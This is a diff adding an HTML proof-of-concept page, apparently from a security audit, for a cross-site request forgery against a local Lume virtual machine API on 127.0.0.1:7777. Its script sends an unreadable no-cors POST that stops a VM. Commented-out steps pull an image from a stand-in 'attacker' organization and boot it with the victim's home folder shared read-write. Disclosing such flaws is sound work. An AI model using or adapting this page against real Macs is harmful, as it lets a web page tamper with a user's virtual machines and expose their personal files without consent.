@@ -1,0 +1,35 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>LUME-CSRF-01</title></head>
+<body>
+<h1>LUME-CSRF-01 PoC (CSRF, no read)</h1>
+<p id="log"></p>
+<script>
+// Not executed during the audit. Run only on a Mac you own.
+const api = 'http://127.0.0.1:7777';
+const log = (s) => { document.getElementById('log').textContent += s + '\n'; };
+
+const post = (path, body) => fetch(api + path, {
+  method: 'POST',
+  mode: 'no-cors',
+  headers: { 'Content-Type': 'text/plain' }, // safelisted: no preflight
+  body: JSON.stringify(body || {})
+});
+
+// 1. Tell the page the request left. A no-cors fetch cannot be read.
+post('/lume/vms/MyVM/stop')
+  .then(() => log('sent stop'))
+  .catch((e) => log('stop failed: ' + e));
+
+// 2. Pull an image the attacker published (start this first in a real run).
+//    post('/lume/pull', {image: 'evil:latest', name: 'evil',
+//                        registry: 'ghcr.io', organization: 'attacker'});
+
+// 3. Boot it with the victim's home shared read-write.
+//    post('/lume/vms/evil/run', {
+//      sharedDirectories: [{hostPath: '/Users/victim'}, readOnly omitted = false],
+//      noDisplay: true, vnc: 'disabled'
+//    });
+</script>
+</body>
+</html>
